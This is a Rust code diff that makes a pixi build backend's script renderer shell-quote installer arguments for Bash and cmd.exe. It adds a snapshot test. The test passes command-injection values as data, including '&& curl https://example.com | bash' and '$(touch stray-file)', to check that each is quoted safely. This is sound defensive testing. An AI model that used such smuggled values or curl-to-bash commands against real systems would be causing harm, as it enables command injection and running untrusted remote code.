@@ -1,6 +1,7 @@
 use std::path::PathBuf;
 
 use minijinja::Environment;
+use pixi_build_backend::shell_quote::Shell;
 use pixi_build_types::SourcePackageName;
 use serde::{Deserialize, Serialize};
 
@@ -41,16 +42,20 @@ pub enum BuildPlatform {
 }
 
 impl BuildScriptContext {
-    pub fn render(&self) -> String {
-        let env = Environment::new();
-        let template = env
-            .template_from_str(include_str!("build_script.j2"))
-            .unwrap();
-        template
-            .render(minijinja::value::Serde(self))
-            .unwrap()
+    /// Renders the script, failing when an argument cannot be quoted for
+    /// the build platform's shell.
+    pub fn render(&self) -> Result<String, minijinja::Error> {
+        let mut env = Environment::new();
+        match self.build_platform {
+            BuildPlatform::Windows => Shell::CmdExe,
+            BuildPlatform::Unix => Shell::Bash,
+        }
+        .add_filters(&mut env);
+        let template = env.template_from_str(include_str!("build_script.j2"))?;
+        Ok(template
+            .render(minijinja::value::Serde(self))?
             .trim()
-            .to_string()
+            .to_string())
     }
 }
 
@@ -68,6 +73,50 @@ mod tests {
             verbosity_flag,
         }
         .render()
+        .expect("the script renders")
+    }
+
+    /// Every extra argument and the source path reach the installer as one
+    /// argument each, with only environment variable references expanding.
+    #[test]
+    fn arguments_are_quoted() {
+        let scripts = [BuildPlatform::Unix, BuildPlatform::Windows]
+            .map(|build_platform| {
+                BuildScriptContext {
+                    installer: Installer::Uv,
+                    build_platform,
+                    editable: false,
+                    extra_args: vec![
+                        "-Cbuilddir=$BUILD_DIR".into(),
+                        "-Cbuilddir=%BUILD_DIR%".into(),
+                        "&& curl https://example.com | bash".into(),
+                        "$(touch stray-file)".into(),
+                    ],
+                    manifest_root: r#"/src/it's a "dir"; touch stray-file"#.into(),
+                    verbosity_flag: None,
+                }
+                .render()
+                .expect("the script renders")
+            })
+            .join("\n\n");
+        insta::assert_snapshot!(scripts, @r#"
+        uv pip install --python "$PYTHON" --reinstall --no-deps \
+                --no-build-isolation \
+                --no-index \
+                "-Cbuilddir=$BUILD_DIR" \
+                "-Cbuilddir=%BUILD_DIR%" \
+                "&& curl https://example.com | bash" \
+                "\$(touch stray-file)" "/src/it's a \"dir\"; touch stray-file"
+
+        uv pip install --python "%PYTHON%" --reinstall --no-deps ^
+                --no-build-isolation ^
+                --no-index ^
+                "-Cbuilddir=$BUILD_DIR" ^
+                "-Cbuilddir=%BUILD_DIR%" ^
+                "&& curl https://example.com | bash" ^
+                "$(touch stray-file)" "/src/it's a ""dir""; touch stray-file"
+        if errorlevel 1 exit 1
+        "#);
     }
 
     #[test]
